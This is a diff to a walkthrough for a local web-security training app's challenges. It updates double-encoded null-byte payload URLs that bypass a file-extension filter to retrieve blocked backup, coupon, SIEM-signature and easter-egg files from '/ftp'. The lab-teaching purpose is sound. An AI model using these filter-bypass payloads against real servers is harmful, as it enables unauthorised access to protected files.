@@ -645,7 +645,7 @@ Inspect the error response or browser console. The challenge is triggered by the
 3. Request the same file with the double-encoded null-byte suffix:
 
    ```text
-   http://localhost:3000/ftp/package.json.bak%2500.adoc
+   http://localhost:3000/ftp/package.json.bak%2500.md
    ```
 4. Open the recovered backup and inspect its dependency lists.
 
@@ -655,7 +655,7 @@ Inspect the error response or browser console. The challenge is triggered by the
 2. Request it with the double-encoded null-byte suffix:
 
    ```text
-   http://localhost:3000/ftp/coupons_2013.adoc.bak%2500.adoc
+   http://localhost:3000/ftp/coupons_2013.md.bak%2500.md
    ```
 3. Open the recovered backup and check the Score Board.
 
@@ -719,7 +719,7 @@ Inspect the error response or browser console. The challenge is triggered by the
 2. Request the SIEM signature file using the double-encoded null-byte suffix:
 
    ```text
-   http://localhost:3000/ftp/suspicious_errors.yml%2500.adoc
+   http://localhost:3000/ftp/suspicious_errors.yml%2500.md
    ```
 3. Download the file and check the Score Board.
 
@@ -728,7 +728,7 @@ Inspect the error response or browser console. The challenge is triggered by the
 1. Retrieve the `eastere.gg` file from `/ftp` using the Poison Null Byte path:
 
    ```text
-   http://localhost:3000/ftp/eastere.gg%2500.adoc
+   http://localhost:3000/ftp/eastere.gg%2500.md
    ```
 2. Base64-decode the string inside the file. It becomes:
 
@@ -748,10 +748,10 @@ Inspect the error response or browser console. The challenge is triggered by the
 This challenge is completed as a side effect of retrieving one of the blocked `/ftp` files using a double-encoded null byte. Use any one of these local paths:
 
 ```text
-/ftp/package.json.bak%2500.adoc
-/ftp/coupons_2013.adoc.bak%2500.adoc
-/ftp/suspicious_errors.yml%2500.adoc
-/ftp/eastere.gg%2500.adoc
+/ftp/package.json.bak%2500.md
+/ftp/coupons_2013.md.bak%2500.md
+/ftp/suspicious_errors.yml%2500.md
+/ftp/eastere.gg%2500.md
 ```
 
 Open one of the recovered files and check the Score Board.
